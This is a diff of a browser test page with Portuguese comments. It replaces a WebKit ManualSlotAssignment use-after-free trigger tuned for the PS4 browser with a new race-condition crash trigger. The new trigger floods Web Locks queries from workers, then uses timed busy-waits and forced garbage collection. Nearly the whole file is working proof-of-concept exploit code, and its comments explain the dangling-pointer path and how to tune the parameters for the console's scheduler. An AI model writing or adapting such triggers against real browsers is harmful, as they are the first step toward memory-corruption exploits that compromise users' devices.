@@ -1,205 +1,91 @@
 <!DOCTYPE html>
 <html>
-<head>
-<meta charset="utf-8">
-<title>ManualSlotAssignment UAF — PS4 Browser Adaptation</title>
-<style>
-  body { font-family: monospace; background: #111; color: #ccc; padding: 16px; font-size: 13px; }
-  #log { white-space: pre; line-height: 1.6; }
-  .ok   { color: #4f4; }
-  .warn { color: #fa0; }
-  .err  { color: #f44; }
-  .info { color: #48f; }
-</style>
-</head>
 <body>
-<div id="log">Iniciando...\n</div>
+<p id="s">verificando...</p>
 <script>
-'use strict';
-
-/* ─────────────────────────────────────────────
-   DIAGNÓSTICO: verifica suporte das APIs no PS4
-   ───────────────────────────────────────────── */
-const log = (msg, cls) => {
-    const el = document.getElementById('log');
-    const span = document.createElement('span');
-    if (cls) span.className = cls;
-    span.textContent = msg + '\n';
-    el.appendChild(span);
-};
-
-log('[DIAG] Checando APIs necessárias...', 'info');
-
-const support = {
-    manualSlot: false,
-    assignFn:   false,
-    gcCtrl:     !!window.GCController,
-    gcFn:       typeof gc === 'function',
-};
-
-try {
-    const h = document.createElement('div');
-    const sr = h.attachShadow({ mode: 'open', slotAssignment: 'manual' });
-    support.manualSlot = true;
-    const s = sr.appendChild(document.createElement('slot'));
-    if (typeof s.assign === 'function') support.assignFn = true;
-} catch(e) {}
-
-log(`  slotAssignment:'manual'  → ${support.manualSlot ? '✓ OK' : '✗ NÃO SUPORTADO'}`,
-    support.manualSlot ? 'ok' : 'err');
-log(`  slot.assign()            → ${support.assignFn ? '✓ OK' : '✗ NÃO SUPORTADO'}`,
-    support.assignFn ? 'ok' : 'err');
-log(`  GCController.collect()   → ${support.gcCtrl ? '✓ disponível' : '✗ ausente (usando fallback)'}`,
-    support.gcCtrl ? 'ok' : 'warn');
-log(`  gc() global              → ${support.gcFn  ? '✓ disponível' : '✗ ausente'}`,
-    support.gcFn ? 'ok' : 'warn');
-
-if (!support.manualSlot || !support.assignFn) {
-    log('\n[ERRO] APIs de Manual Slot Assignment não suportadas nesta versão.', 'err');
-    log('O código C++ vulnerável existe mas não é acessível via JS nesta build.', 'warn');
-    // stop
+// Pré-requisito: confirmar que a API existe
+if (typeof navigator.locks === 'undefined') {
+    document.getElementById('s').textContent = 'Web Locks API ausente no PS4';
+    throw 0;
 }
 
-/* ─────────────────────────────────────────────
-   ESTRATÉGIA DE GC PARA PS4 / WebKit sem GCController
+const workerSrc = `
+  if (typeof navigator.locks === 'undefined') { self.postMessage('no-api'); self.close(); }
 
-   O WeakHashMap só nula os WeakPtrs quando o GC roda um sweep completo.
-   Sem GCController, usamos pressão de heap via ArrayBuffers para forçar
-   o JSC a rodar um full GC antes das fases de pump+trigger.
+  // Lote 1: queries antes de sinalizar (ficam in-flight na main thread queue)
+  for (let i = 0; i < 800; i++) self.navigator.locks.query();
 
-   Por ser assíncrono, o teste tem 4 fases separadas por setTimeout:
-     Fase 1 (sync) : setup de todos os casos
-     Fase 2 (async): pressão de memória → GC deve rodar
-     Fase 3 (async): força layout (offsetHeight)
-     Fase 4 (async): trigger de todos os casos
-   ───────────────────────────────────────────── */
+  self.postMessage('ready');
 
+  // Lote 2: queries APÓS sinalizar — essas chegam na main thread DEPOIS do
+  // onmessage, quando o worker context pode já ter sido removido do mapa
+  for (let i = 0; i < 800; i++) self.navigator.locks.query();
+
+  // Encerrar explicitamente para disparar cleanup no worker thread
+  // imediatamente, em vez de esperar terminate() externo
+  self.close();
+`;
+
+function makeWorker() {
+    try {
+        const b = new Blob([workerSrc], { type: 'application/javascript' });
+        return new Worker(URL.createObjectURL(b));
+    } catch(_) {}
+    try {
+        return new Worker('data:application/javascript,' + encodeURIComponent(workerSrc));
+    } catch(_) {}
+    return null;
+}
+
+// GC por pressão de memória (sem $vm)
 function forceGC() {
-   function gcRec(n) {
-          if (n < 1)
-              return {};
-          var temp = {i: "ab" + i + (i / 100000)};
-          temp += "foo";
-          gcRec(n-1);
+    let sink = [];
+    for (let i = 0; i < 80; i++) sink.push(new Float64Array(128 * 1024));
+    sink = null;
+}
+
+let iter = 0;
+const MAX = 400;
+
+function spawn() {
+    if (iter >= MAX) {
+        document.getElementById('s').textContent = `Concluído sem crash: ${iter} iterações`;
+        return;
     }
-    for (var i = 0; i < 10000; i++)
-    gcRec(10);
+    document.getElementById('s').textContent = `iter ${++iter}`;
+
+    const w = makeWorker();
+    if (!w) {
+        document.getElementById('s').textContent = 'Worker creation falhou';
+        return;
+    }
+
+    w.onerror = e => {
+        document.getElementById('s').textContent = `Worker error: ${e.message}`;
+        setTimeout(spawn, 0);
+    };
+
+    w.onmessage = e => {
+        if (e.data === 'no-api') {
+            document.getElementById('s').textContent = 'locks.query() ausente no worker';
+            return;
+        }
+
+        // CRÍTICO: busy-wait para dar CPU time ao worker thread completar
+        // o cleanup e remover ScriptExecutionContextIdentifier do mapa global
+        // ANTES de a main thread processar os lambdas callOnMainThread pendentes.
+        // Ajustar entre 2–10ms dependendo do scheduling do FreeBSD/Orbis.
+        const deadline = Date.now() + 5;
+        while (Date.now() < deadline) { /* spin */ }
+
+        // GC para tentar materializar corrupção deferida
+        forceGC();
+
+        setTimeout(spawn, 0);
+    };
 }
 
-/* ─────────────────────────────────────────────
-   FASE 1: Setup — idêntico ao original
-   ───────────────────────────────────────────── */
-function setup(ghosts, pumps) {
-    const host = document.body.appendChild(document.createElement('div'));
-    // Estilo invisível para não poluir a tela mas ainda ter renderer
-    host.style.cssText = 'position:absolute;width:1px;height:1px;overflow:hidden;';
-
-    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
-
-    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const otherSlot  = shadowRoot.appendChild(document.createElement('slot'));
-    const childA = host.appendChild(document.createElement('span'));
-    const childB = host.appendChild(document.createElement('span'));
-    targetSlot.assign(childA);
-    otherSlot.assign(childB);
-
-    // Acumula entradas "fantasma" no WeakHashMap com WeakPtrs que serão
-    // nuladas pelo GC após os slots serem removidos do DOM
-    for (let i = 0; i < ghosts; i++)
-        shadowRoot.appendChild(document.createElement('slot')).remove();
-
-    return { host, targetSlot, pumps };
-}
-
-/* ─────────────────────────────────────────────
-   FASE 4: Trigger — idêntico ao original
-   Requer: GC já rodou (WeakPtrs nulas) + layout feito (renderers existem)
-   ───────────────────────────────────────────── */
-function trigger({ host, targetSlot, pumps }) {
-    // Avança o contador de operações do WeakHashMap até próximo do threshold.
-    // assignedNodesForSlot chama m_slots.ensure → incrementa contador interno.
-    // Threshold ≈ 2 * N (N = número de entradas incluindo fantasmas nulados).
-    for (let i = 0; i < pumps; i++)
-        targetSlot.assignedNodes();
-
-    // assign() → slotManualAssignmentDidChange → pega ponteiro bruto via
-    //   assignedNodesForSlot → tearDownRenderersAfterSlotChange →
-    //   ComposedTreeIterator visita otherSlot → re-entra assignedNodesForSlot →
-    //   m_slots.ensure dispara cleanup amortizado → rehash libera bucket array →
-    //   scheduleSlotChangeEventIfNeeded derreferencia ponteiro dangling → UAF
-    targetSlot.assign(host.appendChild(document.createElement('span')));
-    host.remove();
-}
-
-/* ─────────────────────────────────────────────
-   ORQUESTRADOR ASSÍNCRONO
-
-   Parâmetros ajustados para o PS4:
-   - ghosts: 15..120 (janela mais larga, pois a versão do WTF pode ter
-     capacidades iniciais de tabela diferentes)
-   - pumps: ghosts*1 .. ghosts*4 (margem extra para cobrir variações
-     de threshold causadas por diferenças no tamanho inicial da tabela)
-   - step: incremento de 5 em ghosts (mais granular que o original)
-   ───────────────────────────────────────────── */
-function run() {
-    if (!support.manualSlot || !support.assignFn) return;
-
-    log('\n[FASE 1] Construindo casos de teste...', 'info');
-    const cases = [];
-    for (let ghosts = 15; ghosts <= 120; ghosts += 5)
-        for (let pumps = ghosts; pumps <= ghosts * 4; pumps++)
-            cases.push(setup(ghosts, pumps));
-
-    log(`  ${cases.length} casos criados.`);
-
-    // yield ao event loop antes do GC
-    setTimeout(() => {
-        log('\n[FASE 2] Forçando GC...', 'info');
-        const method = forceGC();
-        log(`  Método usado: ${method}`, 'warn');
-
-        // Segundo yield: dá tempo ao JSC para rodar o sweep
-        setTimeout(() => {
-            // Terceiro yield para garantir que GC incremental completou
-            setTimeout(() => {
-                log('\n[FASE 3] Forçando layout (criando renderers)...', 'info');
-                // Força um layout completo — todos os hosts agora têm renderer,
-                // necessário para que tearDownRenderersAfterSlotChange traversal funcione
-                void document.body.offsetHeight;
-                log(`  offsetHeight = ${document.body.offsetHeight}`);
-
-                // yield final antes dos triggers
-                setTimeout(() => {
-                    log('\n[FASE 4] Executando triggers...', 'info');
-                    log('  (crash = vulnerável | sem crash = patchado ou GC não disparou)','warn');
-
-                    let done = 0;
-                    for (const testCase of cases) {
-                        trigger(testCase);
-                        done++;
-                    }
-
-                    log(`\n[OK] Concluído sem crash. ${done} casos executados.`, 'ok');
-                    log('Se o navegador travou/crashou antes desta linha:', 'warn');
-                    log('  → vulnerabilidade confirmada (UAF disparou).', 'warn');
-                    log('Se chegou aqui:', 'ok');
-                    log('  → patch aplicado, GC não disparou no momento certo,', 'ok');
-                    log('    ou parâmetros precisam de ajuste fino.', 'ok');
-
-                    // Dica para ajuste fino se não crashou
-                    log('\n[DICA] Se não crashou, tente aumentar CHUNK em forceGC()', 'info');
-                    log('       ou adicionar mais yields (setTimeout) entre fases.', 'info');
-                }, 100);
-            }, 200);
-        }, 200);
-    }, 50);
-}
-
-// Inicia após o DOM estar pronto
-if (document.readyState === 'loading')
-    document.addEventListener('DOMContentLoaded', run);
-else
-    run();
+window.onload = spawn;
 </script>
 </body>
 </html>
